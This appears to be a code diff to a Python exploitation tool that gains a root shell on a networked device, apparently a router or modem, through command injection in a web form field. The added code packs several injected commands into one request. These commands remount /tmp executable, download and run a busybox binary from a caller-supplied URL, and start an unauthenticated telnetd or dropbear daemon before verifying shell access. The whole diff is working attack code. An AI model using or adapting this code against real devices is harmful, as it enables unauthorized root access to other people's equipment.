@@ -206,96 +206,124 @@ def inject_cmd(client: ZltClient, cmd: str) -> Dict:
     return client.post(INJECT_GOFORM, ids="1 $(%s)" % cmd.strip())
 
 
+def inject_steps(client: ZltClient, cmds) -> Dict:
+    """Run several commands as ONE injected value, in order.
+
+    The handler does not pass shell operators through: a `;` or `&&` chain is
+    accepted with result success and then silently does nothing. Consecutive
+    command substitutions are what works, since each one is still a simple
+    command, so this is how a multi-step sequence lands in one POST (which is
+    all a unit that reboots after every injection allows).
+    """
+    parts = [c.strip() for c in cmds if c and c.strip()]
+    if not parts:
+        raise ValueError("no commands given")
+    return client.post(INJECT_GOFORM,
+                       ids="1 " + "".join("$(%s)" % c for c in parts))
+
+
+def _verify_shell(host: str, port: int, transport: str, *, password: str = "",
+                  source_ip: Optional[str] = None):
+    """Open the transport and prove it runs a command; else None.
+
+    An open port is not a shell: a listener can be the vendor's own daemon with
+    a login we do not have, or an old ssh too weak to negotiate. Only a command
+    that returns output counts, which is why a transport is never reported on a
+    successful connect alone.
+    """
+    try:
+        if transport == "ssh":
+            sh = connect_ssh(host, port=port, username="root",
+                             password=password or "", source_ip=source_ip)
+        else:
+            sh = TelnetShell(host, port=port, source_ip=source_ip)
+            sh.connect(username="root", password=password or "")
+        out = sh.exec("id -u", settle=1.0) or ""
+        if re.search(r"\b\d+\b", out):
+            return sh
+        sh.close()
+    except Exception:  # noqa: BLE001 - any failure means "not usable"
+        return None
+    return None
+
+
 def bootstrap_shell(client: ZltClient, host: str, *, busybox_url: str = "",
                     port: int = TELNET_PORT, ssh_port: int = SSH_PORT,
-                    source_ip: Optional[str] = None,
-                    wait: float = 15.0) -> Dict:
-    """Start a root daemon by injection only, then wait for its port.
+                    password: str = "", source_ip: Optional[str] = None,
+                    wait: float = 25.0) -> Dict:
+    """Start a root shell through the injection, in ONE injected command.
 
-    Ladder, cheapest and least invasive first:
+    The ladder has to be single-shot: on the DEMO build every injected command
+    resets the HTTP connection and reboots the unit seconds later, so a second
+    post never lands and /tmp (tmpfs) is wiped before anything else could run.
+    So one `ids` value remounts /tmp executable, fetches the busybox the caller
+    serves, chmods it, starts its telnetd, and also tries the unit's own busybox
+    telnetd and its native dropbear. Whichever comes up first wins.
 
-    1. the unit's own daemons, for a build that ships one (the DEMO build has
-       /usr/sbin/dropbear with host keys, but no telnetd binary);
-    2. the unit's own busybox telnetd applet, where busybox has it;
-    3. a downloaded busybox, only when the caller serves one.
+    The reset that follows is expected, not a failure: it is swallowed and the
+    ports are polled instead.
 
-    A download needs /tmp executable, and the injected command runs on a build
-    whose /tmp is noexec, so the remount happens right before that step rather
-    than up front.
+    Nothing outside volatile /tmp is written and no nv key is touched, so a
+    reset leaves the unit behaving exactly as before.
 
-    `busybox_url` is where the caller serves its bundled busybox. Everything is
-    unhardcoded: unit, download source and ports all come from the caller.
-
-    Returns {"ok", "steps", "telnet_open", "ssh_open", "transport", "error"}.
+    Returns {"ok", "steps", "telnet_open", "ssh_open", "transport", "error"},
+    where `transport` is set only after a real command ran over it.
     """
     out = {"ok": False, "steps": [], "telnet_open": False, "ssh_open": False,
            "transport": None, "error": ""}
 
-    def done(port_open: bool, transport: str) -> Dict:
-        out.update(ok=port_open, transport=transport if port_open else None)
+    def claim(tr: str) -> Dict:
+        out[("ssh_open" if tr == "ssh" else "telnet_open")] = True
+        out.update(ok=True, transport=tr)
         return out
 
-    def wait_any(t: float) -> bool:
-        end = time.time() + t
-        while time.time() < end:
-            if probe_port(host, port, timeout=1.5, source_ip=source_ip):
-                out["telnet_open"] = True
-                return True
-            if probe_port(host, ssh_port, timeout=1.5, source_ip=source_ip):
-                out["ssh_open"] = True
-                return True
-            time.sleep(0.5)
-        return False
+    # 0. A daemon may already be listening (the boot hook, or an earlier
+    #    bootstrap). Verify before paying for an injection.
+    for tr, p in (("telnet", port), ("ssh", ssh_port)):
+        if probe_port(host, p, timeout=1.0, source_ip=source_ip):
+            sh = _verify_shell(host, p, tr, password=password, source_ip=source_ip)
+            if sh is not None:
+                sh.close()
+                out["steps"].append("already-up")
+                return claim(tr)
 
-    # 0. A daemon may already be listening (another caller bootstrapped it, or
-    #    the unit's own boot hook started it), in which case pay for nothing.
-    if (probe_port(host, port, timeout=1.5, source_ip=source_ip)
-            or probe_port(host, ssh_port, timeout=1.5, source_ip=source_ip)):
-        if wait_any(1.0):
-            return done(True, "ssh" if out["ssh_open"] else "telnet")
-
-    # 1. The unit's own ssh daemon. dropbear daemonizes, so this is one short
-    #    command and no download, which is what the DEMO build can afford.
-    for db in ("/usr/sbin/dropbear", "/dropbear"):
-        keys = "-r /etc/dropbear/dropbear_rsa_host_key -r /etc/dropbear/dropbear_dss_host_key"
-        try:
-            inject_cmd(client, "[ -x %s ] && %s -p %d %s" % (db, db, ssh_port, keys))
-            out["steps"].append("native-dropbear")
-        except Exception:  # noqa: BLE001 - absent binary is not an error here
-            continue
-        if wait_any(max(4.0, wait / 2)):
-            return done(True, "ssh" if out["ssh_open"] else "telnet")
-
-    # 2. The unit's own busybox telnetd applet, where the build keeps it.
-    try:
-        inject_cmd(client, "busybox telnetd -l /bin/sh -p %d" % port)
-        out["steps"].append("own-busybox")
-    except Exception as e:  # noqa: BLE001
-        out["error"] = "injection failed: %s" % e
-        return out
-    if wait_any(max(4.0, wait / 2)):
-        return done(True, "ssh" if out["ssh_open"] else "telnet")
-
-    # 3. A busybox we serve. /tmp is noexec on the DEMO build, so unclamp it
-    #    first; the injected handler can bounce the link, so this is last.
+    # 1. One POST, so everything it starts happens inside this boot. Fetch is
+    #    first: it is the slow step, and the reboot that may follow must not be
+    #    able to cut it off before the daemon can be started.
+    dest = "/tmp/busybox"
+    steps = ["mount -o remount,exec,suid /tmp"]
     if busybox_url:
-        dest = "/tmp/busybox"
-        fetch = ("busybox wget -q '%s' -O %s || wget -q '%s' -O %s"
-                 % (busybox_url, dest, busybox_url, dest))
-        try:
-            inject_cmd(client, "mount -o remount,exec,suid /tmp")
-            out["steps"].append("tmp-exec")
-            inject_cmd(client, fetch + " && chmod +x " + dest)
-            out["steps"].append("fetch-busybox")
-            inject_cmd(client, "%s telnetd -l /bin/sh -p %d" % (dest, port))
-            out["steps"].append("bundled-telnetd")
-        except Exception as e:  # noqa: BLE001
-            out["error"] = "injection failed: %s" % e
-            return out
-        if wait_any(wait):
-            return done(True, "ssh" if out["ssh_open"] else "telnet")
+        steps += ["busybox wget -q '%s' -O %s" % (busybox_url, dest),
+                  "chmod +x %s" % dest,
+                  "%s telnetd -l /bin/sh -p %d" % (dest, port)]
+    steps += ["busybox telnetd -l /bin/sh -p %d" % port,
+              "/usr/sbin/dropbear -p %d -r /etc/dropbear/dropbear_rsa_host_key"
+              " -r /etc/dropbear/dropbear_dss_host_key" % ssh_port]
+    try:
+        inject_steps(client, steps)
+        out["steps"].append("single-shot")
+    except Exception as e:  # noqa: BLE001
+        # The handler drops the connection right after running the command, so
+        # a reset here means the command went out; keep polling either way.
+        out["steps"].append("single-shot-reset")
+        out["error"] = "injection replied with %s" % type(e).__name__
 
-    out["error"] = "no daemon came up (telnet %d / ssh %d)" % (port, ssh_port)
+    # 2. Wait for a listener, then prove it with a command before claiming it.
+    end = time.time() + wait
+    while time.time() < end:
+        for tr, p in (("telnet", port), ("ssh", ssh_port)):
+            if not out[("ssh_open" if tr == "ssh" else "telnet_open")] \
+                    and probe_port(host, p, timeout=1.0, source_ip=source_ip):
+                sh = _verify_shell(host, p, tr, password=password, source_ip=source_ip)
+                if sh is not None:
+                    sh.close()
+                    out["error"] = ""
+                    out["steps"].append("verified-%s" % tr)
+                    return claim(tr)
+        time.sleep(1.0)
+
+    out["error"] = out["error"] or (
+        "no usable shell on telnet %d / ssh %d after injection" % (port, ssh_port))
     return out
 
 
